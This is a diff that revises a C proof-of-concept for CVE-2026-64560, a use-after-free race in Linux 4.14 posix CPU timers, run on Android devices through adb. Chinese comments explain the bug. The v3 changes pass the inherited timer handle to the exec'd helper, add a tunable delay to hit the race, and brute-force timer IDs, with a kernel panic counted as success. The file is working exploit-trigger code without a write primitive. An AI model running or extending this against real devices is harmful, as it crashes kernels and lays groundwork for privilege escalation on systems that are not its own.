@@ -1,24 +1,22 @@
-/* cve_2026_64560_race.c —— CVE-2026-64560 纯触发探针 v2（不写原语、不做堆风水）
+/* cve_2026_64560_race.c —— CVE-2026-64560 纯触发探针 v3（不写原语、不做堆风水）
  *
- * 机理（4.14 代码形态，kernel/time/posix-cpu-timers.c:370）：
- *   posix_cpu_timer_del() 用缓存的 timer->it.cpu.task（旧 leader）去 lock_task_sighand()。
- *   「非 leader 线程 execve()」会在 de_thread() 里杀掉旧 leader、换掉 sighand；
- *   之后对该 timer 调 timer_delete() 时 lock_task_sighand() 返回 NULL，
- *   list_del() 被跳过 ⇒ timer 对象被释放，但节点仍挂在 signal->cpu_timers 上（UAF）。
+ * v3 相对 v2 的两处改进（对应文档 §7 的第 1、2 条）：
+ *   1) **不再猜 timer_t 编码**：直接把 `timer_create()` 返回的原始 handle
+ *      以字符串形式传给 exec 后的新映像；同时在 helper 里对 handle 做
+ *      `timer_gettime()` 自检，打印它是否被 exec 继承、delete 的 errno。
+ *   2) **DELAY_US 参数化**：helper 在 delete 前先 sleep 指定微秒，
+ *      用来对齐「旧 leader 的 sighand 已被 de_thread 清空」的时机。
  *
- * v2 的关键改进（v1 只做并发，窗口几乎打不到）：
- *   1) 在**exec 之前**创建并 arm 一个 CLOCK_PROCESS_CPUTIME_ID 定时器；
- *   2) 把它的 timer_t 编号通过 argv 传给 exec 后的新映像（exec 会继承该定时器）；
- *   3) 新映像里对该编号（及邻近编号）调 timer_delete() —— 此时旧 leader 已死，
- *      正是触发 `sighand == NULL` 分支的时机；
- *   4) 随后再 arm 一个 CPU 定时器并烧 CPU，逼 run_posix_cpu_timers() 遍历被污染的队列。
- *
- * 判读：内核 panic/重启 ⇒ 命中；跑完 "done" 且设备正常 ⇒ 未命中（调参数再试）。
+ * 机理（4.14，kernel/time/posix-cpu-timers.c:370）：
+ *   posix_cpu_timer_del() 用缓存的 timer->it.cpu.task（旧 leader）去
+ *   lock_task_sighand()；非 leader exec 触发 de_thread() 换 leader 后，
+ *   旧 leader 的 sighand 为 NULL ⇒ list_del 被跳过，但对象随后被释放
+ *   ⇒ 已释放节点仍挂在 signal->cpu_timers 上（UAF）。
  *
  * 用法：
  *   adb shell 'cd /data/local/tmp && ./cve_64560'
- *   adb shell 'cd /data/local/tmp && ROUNDS=300 CHILDREN=8 ./cve_64560'
- *   adb shell 'cd /data/local/tmp && ./cve_64560 --helper 3   # 内部使用'
+ *   adb shell 'cd /data/local/tmp && ROUNDS=200 CHILDREN=8 DELAY_US=5000 ./cve_64560'
+ *   adb shell 'cd /data/local/tmp && ./cve_64560 --helper <handle> <delay_us>'
  */
 #define _GNU_SOURCE
 #include <errno.h>
@@ -44,21 +42,39 @@ static void burn_cpu_ms(int ms) {
     }
 }
 
-/* exec 后的新映像：删除继承来的定时器（旧 leader 已死 → sighand==NULL 分支），
- * 再 arm 一个新定时器并烧 CPU，逼 run_posix_cpu_timers() 遍历队列。 */
-static int helper_main(long id0) {
+/* exec 后的新映像 */
+static int helper_main(unsigned long handle, int delay_us) {
     struct sigevent sev;
+    struct itimerspec probe;
     memset(&sev, 0, sizeof(sev));
     sev.sigev_notify = SIGEV_NONE;
 
-    /* 1) 触发：删掉继承来的（挂在已死 leader 上的）定时器 */
-    (void)id0;
-    for (long d = 1; d <= 256; d++) {          /* 两种编码都扫一遍 */
-        timer_delete((timer_t)(unsigned long)d);
-        timer_delete((timer_t)((unsigned long)d << 1));
+    if (delay_us > 0) usleep((useconds_t)delay_us);
+
+    /* --- 1) handle 自检：确认定时器是否被 exec 继承 --- */
+    errno = 0;
+    int got = (handle > 0x1000) ? timer_gettime((timer_t)handle, &probe) : -2;
+    int get_errno = errno;
+
+    /* --- 2) 删除（旧 leader 已死 ⇒ 期望走 sighand==NULL 分支） --- */
+    errno = 0;
+    int del = timer_delete((timer_t)handle);
+    int del_errno = errno;
+
+    fprintf(stderr, "[64560][helper] handle=%lu delay=%dus gettime=%d(errno=%d) delete=%d(errno=%d)\n",
+            handle, delay_us, got, get_errno, del, del_errno);
+
+    /* 若原始 handle 无效，再扫一遍两种常见编码（保守兜底） */
+    if (del != 0) {
+        unsigned long base = handle >> 1;
+        for (unsigned long d = 1; d <= 64; d++) {
+            timer_delete((timer_t)d);
+            timer_delete((timer_t)(d << 1));
+            if (base) { timer_delete((timer_t)(base + d)); }
+        }
     }
 
-    /* 2) 放大：再 arm 一个 CPU 定时器 + 烧 CPU，走 run_posix_cpu_timers() */
+    /* --- 3) 放大：再 arm 一个 CPU 定时器 + 烧 CPU，逼 run_posix_cpu_timers() --- */
     timer_t t = 0;
     if (timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &t) == 0) {
         struct itimerspec its;
@@ -71,46 +87,47 @@ static int helper_main(long id0) {
     return 0;
 }
 
-struct exec_arg { long id; };
+struct exec_arg { unsigned long handle; int delay_us; };
 
 static void *exec_thread(void *arg) {
-    long id = ((struct exec_arg *)arg)->id;
-    char idbuf[32];
-    snprintf(idbuf, sizeof(idbuf), "%ld", id);
-    char *argv[] = { g_self, (char *)"--helper", idbuf, NULL };
+    struct exec_arg *a = (struct exec_arg *)arg;
+    char hbuf[32], dbuf[32];
+    snprintf(hbuf, sizeof(hbuf), "%lu", a->handle);
+    snprintf(dbuf, sizeof(dbuf), "%d", a->delay_us);
+    char *argv[] = { g_self, (char *)"--helper", hbuf, dbuf, NULL };
     char *envp[] = { NULL };
-    execve(g_self, argv, envp);       /* 非 leader 线程 exec ⇒ de_thread() */
+    int e=errno; execve(g_self, argv, envp); e=errno;
+    fprintf(stderr,"[64560] execve failed errno=%d (%s)\n", e, strerror(e));
     _exit(111);
 }
 
-/* 一个子进程：先建/arm 进程级 CPU 定时器，再让非 leader 线程 exec 自己 */
-static int child_attempt(void) {
+static int child_attempt(int delay_us) {
     struct sigevent sev;
     memset(&sev, 0, sizeof(sev));
     sev.sigev_notify = SIGEV_NONE;
 
     timer_t t;
     if (timer_create(CLOCK_PROCESS_CPUTIME_ID, &sev, &t) != 0) _exit(112);
+
     struct itimerspec its;
     memset(&its, 0, sizeof(its));
-    its.it_value.tv_nsec = 1000;              /* 1us 后到期，尽快入队 */
+    its.it_value.tv_nsec = 1000;         /* 1us 后到期，尽快入队 */
     its.it_interval.tv_nsec = 1000;
     timer_settime(t, 0, &its, NULL);
 
-    /* timer_t 在 4.14 里是 (id<<1) 的形式，反推编号传下去 */
-    long id = ((unsigned long)t) >> 1;
-
     pthread_t th;
-    struct exec_arg a = { .id = id };
+    struct exec_arg a = { .handle = (unsigned long)t, .delay_us = delay_us };
     if (pthread_create(&th, NULL, exec_thread, &a) != 0) _exit(113);
 
-    /* exec 会杀掉本线程组其它线程；走到这里是 exec 失败 */
-    for (;;) pause();
+    for (;;) pause();                    /* exec 会杀掉本线程组其它线程 */
 }
 
 int main(int argc, char **argv) {
-    if (argc > 1 && strcmp(argv[1], "--helper") == 0)
-        return helper_main(argc > 2 ? atol(argv[2]) : 1);
+    if (argc > 1 && strcmp(argv[1], "--helper") == 0) {
+        unsigned long h = argc > 2 ? strtoul(argv[2], NULL, 0) : 1;
+        int d = argc > 3 ? atoi(argv[3]) : 0;
+        return helper_main(h, d);
+    }
 
     ssize_t n = readlink("/proc/self/exe", g_self, sizeof(g_self) - 1);
     if (n <= 0) snprintf(g_self, sizeof(g_self), "%s", "/data/local/tmp/cve_64560");
@@ -118,15 +135,17 @@ int main(int argc, char **argv) {
 
     int rounds   = getenv("ROUNDS")   ? atoi(getenv("ROUNDS"))   : 100;
     int children = getenv("CHILDREN") ? atoi(getenv("CHILDREN")) : 8;
+    int delay_us = getenv("DELAY_US") ? atoi(getenv("DELAY_US")) : 0;
 
-    fprintf(stderr, "[64560] self=%s rounds=%d children=%d\n", g_self, rounds, children);
+    fprintf(stderr, "[64560] self=%s rounds=%d children=%d delay_us=%d\n",
+            g_self, rounds, children, delay_us);
 
     for (int r = 0; r < rounds; r++) {
         pid_t pids[64];
         if (children > 64) children = 64;
         for (int c = 0; c < children; c++) {
             pid_t pid = fork();
-            if (pid == 0) child_attempt();
+            if (pid == 0) child_attempt(delay_us);
             pids[c] = pid;
         }
         for (int c = 0; c < children; c++)
